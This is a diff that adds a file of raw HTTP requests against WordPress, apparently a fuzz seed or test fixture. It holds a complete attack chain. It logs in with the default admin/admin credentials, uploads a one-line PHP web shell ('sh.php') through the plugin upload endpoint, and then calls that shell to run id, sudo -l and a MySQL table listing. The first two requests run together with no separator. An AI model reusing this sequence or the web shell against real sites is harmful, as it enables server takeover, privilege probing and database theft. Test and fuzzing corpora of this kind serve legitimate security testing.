@@ -1,0 +1,24 @@
+POST /wp-login.php HTTP/1.1
+Host: a
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 19
+
+log=admin&pwd=adminPOST /wp-admin/update.php?action=upload-plugin HTTP/1.1
+Host: a
+Cookie: wordpress_logged_in=admin%7C0000000000000000
+Content-Type: multipart/form-data; boundary=XX
+Content-Length: 150
+
+--XX
+Content-Disposition: form-data; name="pluginzip"; filename="sh.php"
+Content-Type: application/x-php
+
+<?php system($_GET["cmd"]); ?>
+--XX--
+GET /wp-content/uploads/2026/12/sh.php?cmd=id%3Bsudo+-l%3Bmysql+-e+%22show+tables%22 HTTP/1.1
+Host: a
+
+GET /wp-admin/plugin-install.php HTTP/1.1
+Host: a
+Connection: close
+
